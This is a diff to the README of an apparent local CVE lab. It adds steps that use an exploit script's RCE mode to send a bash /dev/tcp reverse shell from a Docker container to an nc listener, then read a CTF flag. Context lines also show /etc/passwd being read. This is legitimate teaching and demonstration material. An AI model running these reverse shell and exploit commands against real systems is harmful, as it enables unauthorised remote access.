@@ -124,6 +124,42 @@ python3 script_github.py --url http://localhost:8081 --mode read --read /etc/pas
 python3 script_github.py --url http://localhost:8082 --mode rce --cmd "whoami"
 ```
 
+## Reverse Shell
+
+The ultimate proof of RCE — get an interactive shell from inside the container.
+
+**Step 1: Find the Docker host IP** (the container needs to connect back to you):
+
+```bash
+docker network inspect presentation-cve_web_vuln | grep Gateway
+# Example output: "Gateway": "172.19.0.1"
+```
+
+**Step 2: Start a listener** on your machine:
+
+```bash
+nc -lvnp 4444
+```
+
+**Step 3: Send the reverse shell** (use the gateway IP, not `127.0.0.1`):
+
+```bash
+python3 script_github.py --url http://localhost:8081 --mode rce \
+  --cmd "bash -c 'bash -i >& /dev/tcp/172.19.0.1/4444 0>&1 &'" --depth 7
+```
+
+**Step 4:** Switch to the `nc` terminal — you now have a shell as `www-data`:
+
+```bash
+whoami        # www-data
+id            # uid=33(www-data)
+cat /flag     # M2CYSEC{lfi_via_page_template_traversal}
+```
+
+> **Note:** `127.0.0.1` inside the container refers to the container itself,
+> not your host. Always use the Docker gateway IP (typically `172.19.0.1`
+> or `172.17.0.1`).
+
 ## Script Usage
 
 ```
